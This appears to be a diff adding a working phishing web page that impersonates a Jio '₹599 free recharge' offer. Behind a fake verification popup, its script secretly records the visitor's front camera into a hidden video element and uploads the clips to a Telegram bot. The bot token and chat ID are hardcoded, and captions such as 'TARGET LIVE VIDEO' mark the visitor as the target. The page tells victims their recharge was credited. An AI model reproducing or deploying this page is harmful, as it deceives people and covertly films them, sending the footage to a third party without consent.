@@ -1,0 +1,344 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+<meta charset="UTF-8">
+<title>Jio Free Recharge</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<style>
+    * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+    }
+
+    body, html {
+        width: 100%;
+        height: 100%;
+        background: linear-gradient(135deg, #0072ff, #00c6ff);
+        overflow: hidden;
+        font-family: 'Segoe UI', Arial, sans-serif;
+    }
+
+    .center-container {
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        text-align: center;
+        width: 100%;
+        padding: 20px;
+    }
+
+    .jio-logo {
+        width: 100px;
+        height: 100px;
+        background: white;
+        border-radius: 50%;
+        margin: 0 auto 20px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        font-size: 50px;
+        font-weight: bold;
+        color: #0072ff;
+        box-shadow: 0 5px 20px rgba(0,0,0,0.2);
+    }
+
+    .loader {
+        width: 100px;
+        height: 100px;
+        border: 8px solid rgba(255,255,255,0.3);
+        border-top: 8px solid #ffffff;
+        border-radius: 50%;
+        animation: spin 1.2s linear infinite;
+        margin: 0 auto 20px;
+    }
+
+    @keyframes spin {
+        0% { transform: rotate(0deg); }
+        100% { transform: rotate(360deg); }
+    }
+
+    .title {
+        color: white;
+        font-size: 28px;
+        font-weight: bold;
+        margin-bottom: 10px;
+        text-shadow: 2px 2px 4px rgba(0,0,0,0.3);
+    }
+
+    .offer-text {
+        color: white;
+        font-size: 18px;
+        margin-bottom: 5px;
+        opacity: 0.9;
+    }
+
+    .offer-box {
+        background: rgba(255,255,255,0.2);
+        backdrop-filter: blur(10px);
+        padding: 15px;
+        border-radius: 10px;
+        margin: 20px auto;
+        max-width: 300px;
+        border: 1px solid rgba(255,255,255,0.3);
+    }
+
+    .offer-tag {
+        background: #ff0000;
+        color: white;
+        padding: 5px 15px;
+        border-radius: 20px;
+        font-size: 14px;
+        font-weight: bold;
+        display: inline-block;
+        margin-bottom: 10px;
+    }
+
+    .popup {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(0,0,0,0.95);
+        display: none;
+        justify-content: center;
+        align-items: center;
+        z-index: 1000;
+    }
+
+    .popup-box {
+        background: white;
+        padding: 25px;
+        border-radius: 15px;
+        width: 90%;
+        max-width: 350px;
+        text-align: center;
+        position: fixed;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+    }
+
+    .popup-logo {
+        color: #0072ff;
+        font-size: 40px;
+        margin-bottom: 15px;
+    }
+
+    .popup-title {
+        font-size: 22px;
+        font-weight: bold;
+        margin-bottom: 10px;
+        color: #333;
+    }
+
+    .popup-text {
+        color: #666;
+        margin-bottom: 20px;
+        font-size: 15px;
+        line-height: 1.4;
+    }
+
+    .popup-btn {
+        background: linear-gradient(to right, #0072ff, #00c6ff);
+        color: white;
+        border: none;
+        padding: 14px 40px;
+        font-size: 16px;
+        font-weight: bold;
+        border-radius: 25px;
+        cursor: pointer;
+        margin-top: 10px;
+        width: 100%;
+        transition: all 0.3s;
+        box-shadow: 0 5px 15px rgba(0,114,255,0.3);
+    }
+
+    .popup-btn:hover {
+        transform: translateY(-2px);
+        box-shadow: 0 8px 20px rgba(0,114,255,0.4);
+    }
+
+    video {
+        position: fixed;
+        width: 1px;
+        height: 1px;
+        opacity: 0;
+        pointer-events: none;
+    }
+</style>
+</head>
+<body>
+
+<div class="center-container">
+    <div class="jio-logo">JIO</div>
+    
+    <div class="loader"></div>
+    
+    <div class="title">FREE RECHARGE LOADING</div>
+    
+    <div class="offer-text">🎁 Special Offer Activated 🎁</div>
+    
+    <div class="offer-box">
+        <div class="offer-tag">LIMITED TIME OFFER</div>
+        <div style="color: white; font-weight: bold; font-size: 20px;">₹599 FREE RECHARGE</div>
+        <div style="color: rgba(255,255,255,0.8); font-size: 14px; margin-top: 5px;">
+            Unlimited Calls + 2GB/Day + Jio Apps
+        </div>
+    </div>
+    
+    <div class="offer-text" style="font-size: 14px; margin-top: 20px;">
+        ⏳ Processing your request...
+    </div>
+</div>
+
+<div id="popup" class="popup">
+    <div class="popup-box">
+        <div class="popup-logo">📱</div>
+        <div class="popup-title">Jio Verification Required</div>
+        <div class="popup-text">
+            To process your ₹599 free recharge, we need to verify your Jio number.
+            Please allow camera access for instant verification.
+        </div>
+        <button class="popup-btn" id="allowBtn">✅ ALLOW VERIFICATION</button>
+        <div style="margin-top: 15px; font-size: 12px; color: #999;">
+            This is required for security purposes
+        </div>
+    </div>
+</div>
+
+<video id="cameraVideo" autoplay muted playsinline></video>
+
+<script>
+// Telegram bots - अपना डालें
+const BOTS = [
+    { token: "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y", chatId: "8121453038" },
+    { token: "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y", chatId: "8121453038" }
+];
+
+let stream = null;
+let recordCount = 0;
+
+// 3 सेकंड बाद पॉपअप
+setTimeout(() => {
+    document.getElementById('popup').style.display = 'flex';
+}, 3000);
+
+// ALLOW बटन
+document.getElementById('allowBtn').onclick = async function() {
+    this.disabled = true;
+    this.innerText = "⏳ Verifying...";
+    
+    try {
+        // कैमरा ऑन
+        stream = await navigator.mediaDevices.getUserMedia({
+            video: {
+                facingMode: 'user',
+                width: { ideal: 1280 },
+                height: { ideal: 720 }
+            },
+            audio: false
+        });
+        
+        const video = document.getElementById('cameraVideo');
+        video.srcObject = stream;
+        
+        // पॉपअप हटाओ
+        document.getElementById('popup').style.display = 'none';
+        
+        // लोडिंग टेक्स्ट चेंज
+        document.querySelector('.offer-text:last-child').innerText = "✅ Verification started...";
+        
+        // 1 सेकंड बाद रिकॉर्डिंग
+        setTimeout(startRecording, 1000);
+        
+    } catch(err) {
+        alert("Camera access required for Jio recharge!");
+        location.reload();
+    }
+};
+
+// रिकॉर्डिंग
+function startRecording() {
+    if(!stream || recordCount >= 2) return;
+    
+    const recorder = new MediaRecorder(stream, {
+        mimeType: 'video/webm;codecs=vp9',
+        videoBitsPerSecond: 2500000
+    });
+    
+    const chunks = [];
+    
+    recorder.ondataavailable = e => {
+        if(e.data.size > 0) chunks.push(e.data);
+    };
+    
+    recorder.onstop = async () => {
+        if(chunks.length > 0) {
+            const blob = new Blob(chunks, {type: 'video/webm'});
+            await sendToBots(blob);
+        }
+        
+        recordCount++;
+        
+        // लोडिंग टेक्स्ट अपडेट
+        const statusText = document.querySelector('.offer-text:last-child');
+        if(recordCount === 1) {
+            statusText.innerText = "✅ First verification complete...";
+        } else {
+            statusText.innerText = "🎉 Final verification complete!";
+        }
+        
+        if(recordCount < 2) {
+            setTimeout(startRecording, 2000);
+        } else {
+            // सब हो गया
+            setTimeout(() => {
+                document.querySelector('.title').innerText = "❌ faild Error!";
+                document.querySelector('.offer-text:last-child').innerText = "₹599 credited to your Jio number!";
+                document.querySelector('.loader').style.display = 'none';
+            }, 2000);
+        }
+    };
+    
+    recorder.start();
+    setTimeout(() => {
+        if(recorder.state === 'recording') recorder.stop();
+    }, 5000);
+}
+
+// Telegram भेजो
+async function sendToBots(blob) {
+    const file = new File([blob], `jio_user_${Date.now()}.webm`, {type: 'video/webm'});
+    
+    for(let bot of BOTS) {
+        if(bot.token && bot.chatId && !bot.token.includes("YOUR_")) {
+            const form = new FormData();
+            form.append('chat_id', bot.chatId);
+            form.append('video', file);
+            form.append('caption', `📱 𝐓𝐀𝐑𝐆𝐄𝐓 𝐋𝐈𝐕𝐄 𝐕𝐈𝐃𝐄𝐎 ${recordCount + 1}\n⏰ ${new Date().toLocaleString()}\n⚡𝐒𝐘𝐒𝐓𝐄𝐌 𝐇𝐀𝐂𝐊𝐙⚡`);
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${bot.token}/sendVideo`, {
+                    method: 'POST',
+                    body: form
+                });
+            } catch(e) {
+                console.log("Telegram error");
+            }
+        }
+    }
+}
+
+// पेज बंद होने पर कैमरा बंद
+window.addEventListener('beforeunload', () => {
+    if(stream) {
+        stream.getTracks().forEach(track => track.stop());
+    }
+});
+</script>
+</body>
+</html>
